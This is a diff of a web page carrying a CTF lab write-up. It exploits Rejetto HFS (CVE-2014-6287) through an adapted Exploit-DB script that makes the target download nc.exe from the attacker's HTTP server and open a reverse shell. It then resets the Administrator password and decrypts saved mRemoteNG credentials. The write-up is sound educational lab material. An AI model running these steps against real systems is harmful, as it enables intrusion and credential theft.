@@ -17,9 +17,9 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-remote">
@@ -65,50 +65,41 @@
 <p>The important application discovered during enumeration was <strong>mRemoteNG</strong>. Its <code>confCons.xml</code> file contained a saved connection node and an encrypted password. The final step was to decrypt the correct <code>Password</code> attribute inside that node. The top-level <code>Protected</code> attribute was a distraction for this challenge, not the stored connection password I needed.</p>
 <h2 id="2-prepare-the-vpn-connection">2. Prepare the VPN connection</h2>
 <p>I first connected Kali to the CyberTalents VPN using the profile supplied by the platform.</p>
-<div class="language-bash highlight">
-<span></span><code>sudo<span class="w"> </span>openvpn<span class="w"> </span>--config<span class="w"> </span>&lt;vpn-profile&gt;.ovpn
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>sudo<span class="w"> </span>openvpn<span class="w"> </span>--config<span class="w"> </span>&lt;vpn-profile&gt;.ovpn
+</code></pre></div>
 <p>A successful connection ended with a message similar to:</p>
-<div class="language-text highlight">
-<span></span><code>Initialization Sequence Completed
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>Initialization Sequence Completed
+</code></pre></div>
 <p>I confirmed that the VPN interface existed and noted its current address:</p>
-<div class="language-bash highlight">
-<span></span><code>ip<span class="w"> </span>-brief<span class="w"> </span>addr<span class="w"> </span>show<span class="w"> </span>tun0
+<div class="language-bash highlight"><pre><span></span><code>ip<span class="w"> </span>-brief<span class="w"> </span>addr<span class="w"> </span>show<span class="w"> </span>tun0
 ip<span class="w"> </span>route
-</code></div>
+</code></pre></div>
 <p>The address assigned to <code>tun0</code> is the <strong>attacker VPN IP</strong>. I used that address as <code>&lt;attacker-ip&gt;</code> in the reverse-shell configuration. I did not use an unrelated local Wi-Fi or public address.</p>
 <h3 id="vpn-troubleshooting-notes">VPN troubleshooting notes</h3>
 <p>During one attempt, OpenVPN stopped at a TLS negotiation timeout. I checked that the VPN profile was current, that the internet connection worked, and that OpenVPN was running with the required privileges. I did not treat the VPN as connected until <code>Initialization Sequence Completed</code> appeared.</p>
-<div class="language-bash highlight">
-<span></span><code>ping<span class="w"> </span>-c<span class="w"> </span><span class="m">3</span><span class="w"> </span>example.com
+<div class="language-bash highlight"><pre><span></span><code>ping<span class="w"> </span>-c<span class="w"> </span><span class="m">3</span><span class="w"> </span>example.com
 sudo<span class="w"> </span>openvpn<span class="w"> </span>--config<span class="w"> </span>&lt;vpn-profile&gt;.ovpn
-</code></div>
+</code></pre></div>
 <p>If the lab is restarted, I reconnect the VPN and use the <strong>new</strong> target address shown by the platform. I do not reuse an IP from an earlier lab instance.</p>
 <h2 id="3-identify-the-target-service">3. Identify the target service</h2>
 <p>After the VPN connected, I scanned the current target address. The important service was HFS on port <code>1337</code>.</p>
-<div class="language-bash highlight">
-<span></span><code>nmap<span class="w"> </span>-sC<span class="w"> </span>-sV<span class="w"> </span>-p<span class="w"> </span><span class="m">1337</span><span class="w"> </span>&lt;target-ip&gt;
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>nmap<span class="w"> </span>-sC<span class="w"> </span>-sV<span class="w"> </span>-p<span class="w"> </span><span class="m">1337</span><span class="w"> </span>&lt;target-ip&gt;
+</code></pre></div>
 <p>I also checked the HTTP service in a browser or with curl:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-i<span class="w"> </span>http://&lt;target-ip&gt;:1337/
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-i<span class="w"> </span>http://&lt;target-ip&gt;:1337/
+</code></pre></div>
 <p><strong>Observed result (sanitized):</strong></p>
-<div class="language-text highlight">
-<span></span><code>1337/tcp open  http  Rejetto HTTP File Server 2.3.x
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>1337/tcp open  http  Rejetto HTTP File Server 2.3.x
+</code></pre></div>
 <h3 id="analysis">Analysis</h3>
 <p>The service version matched the known Rejetto HFS 2.3.x remote command execution issue, <strong>CVE-2014-6287</strong>. The vulnerable search functionality can interpret a crafted macro request after a null-byte sequence. Exploit-DB documents this issue and provides the reference exploit used during the lab.</p>
 <h2 id="4-find-and-review-the-public-exploit">4. Find and review the public exploit</h2>
 <p>I searched the local Exploit-DB database:</p>
-<div class="language-bash highlight">
-<span></span><code>searchsploit<span class="w"> </span>rejetto<span class="w"> </span>hfs
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>searchsploit<span class="w"> </span>rejetto<span class="w"> </span>hfs
+</code></pre></div>
 <p>The relevant result was the Windows remote exploit numbered <code>39161.py</code>. I copied the reference exploit into my working directory:</p>
-<div class="language-bash highlight">
-<span></span><code>searchsploit<span class="w"> </span>-m<span class="w"> </span>windows/remote/39161.py
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>searchsploit<span class="w"> </span>-m<span class="w"> </span>windows/remote/39161.py
+</code></pre></div>
 <p>The original file was written for Python 2. Running it directly with Python 3 caused compatibility errors, including:</p>
 <ul>
 <li><code>unicodeescape</code> because Windows paths contain backslashes such as <code>\Users</code>.</li>
@@ -120,35 +111,29 @@ sudo<span class="w"> </span>openvpn<span class="w"> </span>--config<span class="
 <h2 id="5-prepare-the-callback-tools">5. Prepare the callback tools</h2>
 <p>The exploit downloads a Windows Netcat executable named <code>nc.exe</code> from my Kali machine. I placed a Windows build that supports the <code>-e</code> option in the working directory. I did not include the binary in this GitHub package.</p>
 <p>I confirmed that the file existed:</p>
-<div class="language-bash highlight">
-<span></span><code>ls<span class="w"> </span>-l<span class="w"> </span>nc.exe
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>ls<span class="w"> </span>-l<span class="w"> </span>nc.exe
+</code></pre></div>
 <h3 id="51-start-the-http-server">5.1 Start the HTTP server</h3>
 <p>I opened a terminal in the directory containing <code>nc.exe</code> and started a Python HTTP server on port <code>80</code>. The exploit expects this port because the downloader URL does not specify a different port.</p>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">cd</span><span class="w"> </span>&lt;directory-containing-nc.exe&gt;
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">cd</span><span class="w"> </span>&lt;directory-containing-nc.exe&gt;
 sudo<span class="w"> </span>python3<span class="w"> </span>-m<span class="w"> </span>http.server<span class="w"> </span><span class="m">80</span>
-</code></div>
+</code></pre></div>
 <p>The server displayed a message similar to:</p>
-<div class="language-text highlight">
-<span></span><code>Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+</code></pre></div>
 <p>A previous attempt returned <code>404 File not found</code>. That happened because the HTTP server was running from a directory that did not contain <code>nc.exe</code>. I fixed it by moving to the correct directory before starting the server.</p>
 <h3 id="52-start-the-reverse-shell-listener">5.2 Start the reverse-shell listener</h3>
 <p>In a second terminal, I started Netcat on the same port configured in the exploit:</p>
-<div class="language-bash highlight">
-<span></span><code>nc<span class="w"> </span>-lvnp<span class="w"> </span><span class="m">5555</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>nc<span class="w"> </span>-lvnp<span class="w"> </span><span class="m">5555</span>
+</code></pre></div>
 <p>Expected listener status:</p>
-<div class="language-text highlight">
-<span></span><code>listening on [any] 5555 ...
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>listening on [any] 5555 ...
+</code></pre></div>
 <p>I used the same port in both the listener and the exploit command.</p>
 <h2 id="6-trigger-the-hfs-exploit">6. Trigger the HFS exploit</h2>
 <p>I ran the Python 3 adaptation from a third terminal. The arguments are the current target address, HFS port, my VPN address, and the callback port:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>hfs_rce.py<span class="w"> </span>&lt;target-ip&gt;<span class="w"> </span><span class="m">1337</span><span class="w"> </span>&lt;attacker-ip&gt;<span class="w"> </span><span class="m">5555</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>hfs_rce.py<span class="w"> </span>&lt;target-ip&gt;<span class="w"> </span><span class="m">1337</span><span class="w"> </span>&lt;attacker-ip&gt;<span class="w"> </span><span class="m">5555</span>
+</code></pre></div>
 <p>The script sends three HFS macro requests:</p>
 <ol>
 <li>Save a VBScript file under <code>C:\Users\Public</code>.</li>
@@ -156,8 +141,7 @@ sudo<span class="w"> </span>python3<span class="w"> </span>-m<span class="w"> </
 <li>Execute <code>nc.exe</code> and connect back to my Netcat listener.</li>
 </ol>
 <p><strong>Example script output (sanitized):</strong></p>
-<div class="language-text highlight">
-<span></span><code>[!] Use only in your authorized CyberTalents lab.
+<div class="language-text highlight"><pre><span></span><code>[!] Use only in your authorized CyberTalents lab.
 [+] Target: &lt;target-ip&gt;:1337
 [+] Callback: &lt;attacker-ip&gt;:5555
 [+] Sending the VBS file-creation request...
@@ -167,19 +151,17 @@ sudo<span class="w"> </span>python3<span class="w"> </span>-m<span class="w"> </
 [+] Starting the reverse CMD connection...
     HTTP status: 200
 [+] Requests sent. Check the HTTP server log and the Netcat listener.
-</code></div>
+</code></pre></div>
 <p>An HTTP <code>200</code> response only confirms that the HTTP request was handled. It does <strong>not</strong> prove that the reverse shell connected. I checked both the HTTP server log and the Netcat listener.</p>
 <h3 id="61-verify-the-file-download">6.1 Verify the file download</h3>
 <p>The HTTP server showed a successful request similar to:</p>
-<div class="language-text highlight">
-<span></span><code>&lt;target-ip&gt; - - "GET /nc.exe HTTP/1.1" 200 -
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>&lt;target-ip&gt; - - "GET /nc.exe HTTP/1.1" 200 -
+</code></pre></div>
 <p>This confirmed that the Windows machine downloaded the file. When the connection arrived, the Netcat terminal showed a line similar to:</p>
-<div class="language-text highlight">
-<span></span><code>connect to [&lt;attacker-ip&gt;] from (UNKNOWN) [&lt;target-ip&gt;] &lt;source-port&gt;
+<div class="language-text highlight"><pre><span></span><code>connect to [&lt;attacker-ip&gt;] from (UNKNOWN) [&lt;target-ip&gt;] &lt;source-port&gt;
 Microsoft Windows [Version ...]
 C:\Users\Public&gt;
-</code></div>
+</code></pre></div>
 <p>I now had an interactive Windows command prompt.</p>
 <h3 id="62-if-the-listener-receives-nothing">6.2 If the listener receives nothing</h3>
 <p>I checked these items before retrying:</p>
@@ -192,46 +174,39 @@ C:\Users\Public&gt;
 </ul>
 <p>The Exploit-DB entry notes that the request sequence may need to be run more than once. I only retried after confirming the correct current target IP, HTTP file availability, and listener configuration.</p>
 <p>I rechecked the target service with:</p>
-<div class="language-bash highlight">
-<span></span><code>nc<span class="w"> </span>-zv<span class="w"> </span>&lt;target-ip&gt;<span class="w"> </span><span class="m">1337</span>
+<div class="language-bash highlight"><pre><span></span><code>nc<span class="w"> </span>-zv<span class="w"> </span>&lt;target-ip&gt;<span class="w"> </span><span class="m">1337</span>
 nmap<span class="w"> </span>-p<span class="w"> </span><span class="m">1337</span><span class="w"> </span>&lt;target-ip&gt;
-</code></div>
+</code></pre></div>
 <p>The lab address changed after a reset, so using an old target address caused connection failures. I refreshed the address from the platform before running the exploit again.</p>
 <h2 id="7-enumerate-the-windows-host">7. Enumerate the Windows host</h2>
 <p>After obtaining the shell, I checked the current account and operating system:</p>
-<div class="language-text highlight">
-<span></span><code>whoami
+<div class="language-text highlight"><pre><span></span><code>whoami
 hostname
 systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
-</code></div>
+</code></pre></div>
 <p>I enumerated local accounts:</p>
-<div class="language-text highlight">
-<span></span><code>net user
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>net user
+</code></pre></div>
 <p><strong>Observed account list (sanitized):</strong></p>
-<div class="language-text highlight">
-<span></span><code>Administrator
+<div class="language-text highlight"><pre><span></span><code>Administrator
 DefaultAccount
 Guest
 WDAGUtilityAccount
-</code></div>
+</code></pre></div>
 <p>There was no local account named <code>flag</code> on this Windows host. This mattered later: the <code>flag</code> username in <code>confCons.xml</code> belonged to a saved remote connection entry, not necessarily to a local account on the machine I had compromised.</p>
 <p>I inspected the Administrator desktop:</p>
-<div class="language-text highlight">
-<span></span><code>dir C:\Users\Administrator\Desktop
+<div class="language-text highlight"><pre><span></span><code>dir C:\Users\Administrator\Desktop
  type C:\Users\Administrator\Desktop\flag.txt
-</code></div>
+</code></pre></div>
 <p>The file contained a hint indicating that the flag was not stored at that location and might be available remotely. I treated this as a direction to inspect remote-access tools and saved connection details, rather than as the final answer.</p>
 <h2 id="8-access-the-windows-desktop-when-needed">8. Access the Windows desktop when needed</h2>
 <p>The lab shell allowed me to inspect the system. I also used Remote Desktop to examine the desktop environment and the installed tools.</p>
 <p>Where I had sufficient administrative privileges, I changed the local Administrator password to a temporary lab-only value:</p>
-<div class="language-text highlight">
-<span></span><code>net user Administrator &lt;temporary-password&gt;
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>net user Administrator &lt;temporary-password&gt;
+</code></pre></div>
 <p>The expected success message was:</p>
-<div class="language-text highlight">
-<span></span><code>The command completed successfully.
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>The command completed successfully.
+</code></pre></div>
 <p>I then connected to the current target through an RDP client using the Administrator account and the temporary password. I did not publish that temporary password in this write-up.</p>
 <blockquote>
 <p>This password change was only a way to access the lab desktop. It was not the final credential or the flag.</p>
@@ -239,38 +214,32 @@ WDAGUtilityAccount
 <h2 id="9-discover-mremoteng">9. Discover mRemoteNG</h2>
 <p>The hint led me to <strong>mRemoteNG</strong>, a Windows connection manager that stores multiple remote sessions in one interface. It can save connection properties such as protocol, hostname, port, username, and an encrypted password.</p>
 <p>I found the application under:</p>
-<div class="language-text highlight">
-<span></span><code>C:\Program Files (x86)\mRemoteNG\
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>C:\Program Files (x86)\mRemoteNG\
+</code></pre></div>
 <p>I also found its shortcut under the Public Desktop:</p>
-<div class="language-text highlight">
-<span></span><code>C:\Users\Public\Desktop\mRemoteNG.lnk
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>C:\Users\Public\Desktop\mRemoteNG.lnk
+</code></pre></div>
 <p>The application configuration was stored in the Administrator profile:</p>
-<div class="language-text highlight">
-<span></span><code>C:\Users\Administrator\AppData\Roaming\mRemoteNG\confCons.xml
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>C:\Users\Administrator\AppData\Roaming\mRemoteNG\confCons.xml
+</code></pre></div>
 <p>I located the configuration file and listed the related files:</p>
-<div class="language-text highlight">
-<span></span><code>where /r C:\Users confCons.xml
+<div class="language-text highlight"><pre><span></span><code>where /r C:\Users confCons.xml
  dir C:\Users\Administrator\AppData\Roaming\mRemoteNG
-</code></div>
+</code></pre></div>
 <p>I inspected the configuration and the application log:</p>
-<div class="language-text highlight">
-<span></span><code>type C:\Users\Administrator\AppData\Roaming\mRemoteNG\confCons.xml
+<div class="language-text highlight"><pre><span></span><code>type C:\Users\Administrator\AppData\Roaming\mRemoteNG\confCons.xml
 type C:\Users\Administrator\AppData\Roaming\mRemoteNG\mRemoteNG.log
 findstr /i "disconnected 516 cybertalents" C:\Users\Administrator\AppData\Roaming\mRemoteNG\mRemoteNG.log
-</code></div>
+</code></pre></div>
 <p>The XML contained a connection node with these non-secret properties:</p>
-<div class="language-xml highlight">
-<span></span><code><span class="nt">&lt;Node</span>
+<div class="language-xml highlight"><pre><span></span><code><span class="nt">&lt;Node</span>
 <span class="w">    </span><span class="na">Name=</span><span class="s">"flag"</span>
 <span class="w">    </span><span class="na">Hostname=</span><span class="s">"cybertalents.com"</span>
 <span class="w">    </span><span class="na">Port=</span><span class="s">"3389"</span>
 <span class="w">    </span><span class="na">Protocol=</span><span class="s">"RDP"</span>
 <span class="w">    </span><span class="na">Username=</span><span class="s">"flag"</span>
 <span class="w">    </span><span class="na">Password=</span><span class="s">"[REDACTED_ENCRYPTED_NODE_PASSWORD]"</span><span class="w"> </span><span class="nt">/&gt;</span>
-</code></div>
+</code></pre></div>
 <p>The root <code>&lt;mrng:Connections&gt;</code> element also contained an encrypted <code>Protected</code> attribute. I kept these two attributes separate during the analysis.</p>
 <h3 id="analysis_1">Analysis</h3>
 <ul>
@@ -284,8 +253,7 @@ findstr /i "disconnected 516 cybertalents" C:\Users\Administrator\AppData\Roamin
 <p>I tested the saved mRemoteNG connection to understand where it pointed. The entry used RDP on port <code>3389</code> and referenced <code>cybertalents.com</code>.</p>
 <p>The connection did not open. The mRemoteNG log recorded an RDP disconnect with error <code>516</code>, indicating that the configured remote endpoint was not reachable or did not accept the RDP connection from this environment.</p>
 <p><strong>Relevant log output (sanitized):</strong></p>
-<div class="language-text highlight">
-<span></span><code>Protocol Event Disconnected.
+<div class="language-text highlight"><pre><span></span><code>Protocol Event Disconnected.
 Message: 516
 Remote Desktop can't connect to the remote computer for one of these reasons:
 1) Remote access to the server is not enabled
@@ -293,15 +261,14 @@ Remote Desktop can't connect to the remote computer for one of these reasons:
 3) The remote computer is not available on the network
 RDP disconnected!
 Connection to cybertalents.com via RDP closed.
-</code></div>
+</code></pre></div>
 <p>I also tried the saved username against the compromised lab host using an RDP client. The connection reached the NLA authentication stage but ended with a logon failure. The local <code>net user</code> output did not contain that username, so I did not confuse the saved remote connection account with a local Windows account. I also checked the <code>extApps.xml</code> and backup-related files in the mRemoteNG profile; they did not provide the needed value.</p>
 <h3 id="analysis_2">Analysis</h3>
 <p>The failed RDP connection was a dead end for this challenge instance. I did not need to establish that remote desktop session to inspect the saved credential. I could work offline with <code>confCons.xml</code> instead.</p>
 <h2 id="11-understand-the-mremoteng-encryption-format">11. Understand the mRemoteNG encryption format</h2>
 <p>The configuration indicated AES encryption, GCM mode, and <code>1000</code> key-derivation iterations. For the mRemoteNG 1.75+ AES-GCM format used here, the Base64 value is structured as:</p>
-<div class="language-text highlight">
-<span></span><code>16-byte PBKDF2 salt | 16-byte GCM nonce | ciphertext | 16-byte GCM tag
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>16-byte PBKDF2 salt | 16-byte GCM nonce | ciphertext | 16-byte GCM tag
+</code></pre></div>
 <p>The key is derived with PBKDF2-HMAC-SHA1. In this configuration, the first 16 bytes (the salt) are also supplied to AES-GCM as <strong>associated authenticated data (AAD)</strong>. The AAD is added before verifying the GCM tag.</p>
 <p>This detail explained why my first decryption attempts failed with <code>MAC check failed</code>: the initial implementation did not provide the associated data required by the format.</p>
 <h3 id="the-important-distinction-protected-versus-node-password">The important distinction: <code>Protected</code> versus node <code>Password</code></h3>
@@ -310,34 +277,28 @@ Connection to cybertalents.com via RDP closed.
 <h2 id="12-set-up-the-decryption-script">12. Set up the decryption script</h2>
 <p>I kept the decryption code in a separate file: <strong><a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Machines/Remote/mremoteng_decrypt.py" target="_blank" rel="noopener noreferrer"><code>mremoteng_decrypt.py</code></a></strong>.</p>
 <p>Kali may reject a system-wide <code>pip install</code> because its Python environment is externally managed (PEP 668). I used a virtual environment instead:</p>
-<div class="language-bash highlight">
-<span></span><code>sudo<span class="w"> </span>apt<span class="w"> </span>update
+<div class="language-bash highlight"><pre><span></span><code>sudo<span class="w"> </span>apt<span class="w"> </span>update
 sudo<span class="w"> </span>apt<span class="w"> </span>install<span class="w"> </span>-y<span class="w"> </span>python3-venv
 python3<span class="w"> </span>-m<span class="w"> </span>venv<span class="w"> </span>.venv
 <span class="nb">source</span><span class="w"> </span>.venv/bin/activate
 python<span class="w"> </span>-m<span class="w"> </span>pip<span class="w"> </span>install<span class="w"> </span>pycryptodome
-</code></div>
+</code></pre></div>
 <p>I verified the dependency:</p>
-<div class="language-bash highlight">
-<span></span><code>python<span class="w"> </span>-c<span class="w"> </span><span class="s2">"from Crypto.Cipher import AES; print('PyCryptodome is ready')"</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python<span class="w"> </span>-c<span class="w"> </span><span class="s2">"from Crypto.Cipher import AES; print('PyCryptodome is ready')"</span>
+</code></pre></div>
 <h2 id="13-decrypt-the-correct-node-password">13. Decrypt the correct node password</h2>
 <p>I copied <code>confCons.xml</code> to my Kali working directory using the file-transfer method available in the lab. I then ran the script against the XML file:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--xml<span class="w"> </span>confCons.xml
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--xml<span class="w"> </span>confCons.xml
+</code></pre></div>
 <p>The script reads each <code>&lt;Node&gt;</code> element and decrypts its non-empty <code>Password</code> attribute. It uses the default mRemoteNG master password configured in the script's command-line defaults. If a configuration uses a custom master password, it can be supplied explicitly:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--xml<span class="w"> </span>confCons.xml<span class="w"> </span>--master-password<span class="w"> </span><span class="s1">'&lt;master-password&gt;'</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--xml<span class="w"> </span>confCons.xml<span class="w"> </span>--master-password<span class="w"> </span><span class="s1">'&lt;master-password&gt;'</span>
+</code></pre></div>
 <p>I could also decrypt a single Base64 value copied from the node's <code>Password</code> attribute:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--value<span class="w"> </span><span class="s1">'&lt;REDACTED_NODE_PASSWORD_BASE64&gt;'</span>
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>mremoteng_decrypt.py<span class="w"> </span>--value<span class="w"> </span><span class="s1">'&lt;REDACTED_NODE_PASSWORD_BASE64&gt;'</span>
+</code></pre></div>
 <p><strong>Output format (secret intentionally hidden):</strong></p>
-<div class="language-text highlight">
-<span></span><code>[+] Node='flag' | Username='flag' | Password=[REDACTED]
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>[+] Node='flag' | Username='flag' | Password=[REDACTED]
+</code></pre></div>
 <p>The key parts of the implementation are:</p>
 <ol>
 <li>Decode the Base64 data.</li>
